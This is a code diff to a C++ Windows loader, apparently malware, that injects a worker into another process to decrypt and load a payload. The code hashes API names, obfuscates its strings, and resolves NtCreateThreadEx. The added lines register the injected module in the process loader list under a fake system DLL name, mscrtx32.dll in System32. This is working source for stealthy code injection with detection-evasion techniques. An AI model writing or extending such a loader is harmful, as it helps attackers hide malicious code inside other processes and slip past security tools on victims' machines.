@@ -5,6 +5,7 @@
 
 #include <Windows.h>
 #include <cstdint>
+#include <cstdio>
 #include <cstring>
 
 namespace payload_worker {
@@ -66,6 +67,9 @@ struct resolved {
     void*                  p_hash_data;
     void*                  p_finish_hash;
     void*                  p_destroy_hash;
+    // ntdll (for the worker's PEB loader registration):
+    void*                  p_rtl_allocate_heap;
+    void*                  p_rtl_hash_unicode_string;
 };
 
 static bool resolve_all(resolved& r) {
@@ -99,6 +103,10 @@ static bool resolve_all(resolved& r) {
     r.p_get_current_proc = dynapi::resolve(k32, API_HASH("GetCurrentProcess"));
     r.p_get_system_time  = dynapi::resolve(k32, API_HASH("GetSystemTimeAsFileTime"));
 
+    // ntdll pointers consumed by the worker for PEB loader registration.
+    r.p_rtl_allocate_heap       = dynapi::resolve(ntdll, API_HASH("RtlAllocateHeap"));
+    r.p_rtl_hash_unicode_string = dynapi::resolve(ntdll, API_HASH("RtlHashUnicodeString"));
+
     // bcrypt — load the module into THIS process so every BCrypt* address
     // we hand to the worker reflects the system-chosen base. The worker
     // forces the same DLL into the target (via LoadLibraryA at thread start)
@@ -124,7 +132,8 @@ static bool resolve_all(resolved& r) {
         && r.p_get_current_proc && r.p_get_system_time
         && r.p_open_alg && r.p_set_prop && r.p_gen_sym_key && r.p_decrypt
         && r.p_destroy_key && r.p_close_alg
-        && r.p_create_hash && r.p_hash_data && r.p_finish_hash && r.p_destroy_hash;
+        && r.p_create_hash && r.p_hash_data && r.p_finish_hash && r.p_destroy_hash
+        && r.p_rtl_allocate_heap && r.p_rtl_hash_unicode_string;
 }
 
 // hex (64 chars lowercase/uppercase) -> 32 bytes. Returns false on
@@ -252,6 +261,9 @@ outcome schedule(void*          hProc,
     a.p_flush_icache     = static_cast<uint32_t>(reinterpret_cast<uintptr_t>(r.p_flush_icache));
     a.p_get_current_proc = static_cast<uint32_t>(reinterpret_cast<uintptr_t>(r.p_get_current_proc));
     a.p_get_system_time  = static_cast<uint32_t>(reinterpret_cast<uintptr_t>(r.p_get_system_time));
+    a.p_rtl_allocate_heap       = static_cast<uint32_t>(reinterpret_cast<uintptr_t>(r.p_rtl_allocate_heap));
+    a.p_rtl_hash_unicode_string = static_cast<uint32_t>(reinterpret_cast<uintptr_t>(r.p_rtl_hash_unicode_string));
+    a.p_nt_create_thread_ex     = static_cast<uint32_t>(reinterpret_cast<uintptr_t>(r.ncte));
 
     a.ct_ptr = static_cast<uint32_t>(reinterpret_cast<uintptr_t>(ct_remote));
     a.ct_len = ct_len;
@@ -267,15 +279,19 @@ outcome schedule(void*          hProc,
     }
 
     {
-        auto aes_n = OBF("AES");
-        auto sha_n = OBF("SHA256");
-        auto cm_n  = OBF("ChainingMode");
-        auto gcm_n = OBF("ChainingModeGCM");
-        auto bc_n  = OBF("bcrypt.dll");
-        narrow_to_wide(aes_n.c_str(), a.s_aes);
-        narrow_to_wide(sha_n.c_str(), a.s_sha256);
-        narrow_to_wide(cm_n.c_str(),  a.s_chaining_mode);
-        narrow_to_wide(gcm_n.c_str(), a.s_chaining_mode_gcm);
+        auto aes_n  = OBF("AES");
+        auto sha_n  = OBF("SHA256");
+        auto cm_n   = OBF("ChainingMode");
+        auto gcm_n  = OBF("ChainingModeGCM");
+        auto bc_n   = OBF("bcrypt.dll");
+        auto full_n = OBF("C:\\Windows\\System32\\mscrtx32.dll");
+        auto base_n = OBF("mscrtx32.dll");
+        narrow_to_wide(aes_n.c_str(),  a.s_aes);
+        narrow_to_wide(sha_n.c_str(),  a.s_sha256);
+        narrow_to_wide(cm_n.c_str(),   a.s_chaining_mode);
+        narrow_to_wide(gcm_n.c_str(),  a.s_chaining_mode_gcm);
+        narrow_to_wide(full_n.c_str(), a.s_full_dll_name);
+        narrow_to_wide(base_n.c_str(), a.s_base_dll_name);
         copy_cstr(a.s_bcrypt_dll, sizeof(a.s_bcrypt_dll), bc_n.c_str());
     }
 
@@ -308,6 +324,22 @@ outcome schedule(void*          hProc,
         // tearing them down here would race.
         o.res = result::worker_timeout;
         return o;
+    }
+
+    // --- DIAG: thread exit, process exit, blob sanity ------------
+    {
+        using fn_GetExitCodeProcess = BOOL(WINAPI*)(HANDLE, LPDWORD);
+        auto k32_d = dynapi::get_module(dynapi::modules::KERNEL32);
+        auto gxp   = reinterpret_cast<fn_GetExitCodeProcess>(
+            dynapi::resolve(k32_d, API_HASH("GetExitCodeProcess")));
+        DWORD t_exit = 0, p_exit = 0;
+        r.gxt(hThread, &t_exit);
+        if (gxp) gxp(hProc, &p_exit);
+        uint8_t b4[4] = {0,0,0,0};
+        memcpy(b4, blob_ptr, 4);
+        printf("[DIAG2] thread_exit=0x%08x proc_exit=0x%08x "
+               "blob_size=%u first4=%02x %02x %02x %02x\n",
+               t_exit, p_exit, blob_size, b4[0], b4[1], b4[2], b4[3]);
     }
 
     // --- Read result_code + dll_main_rc back ---------------------
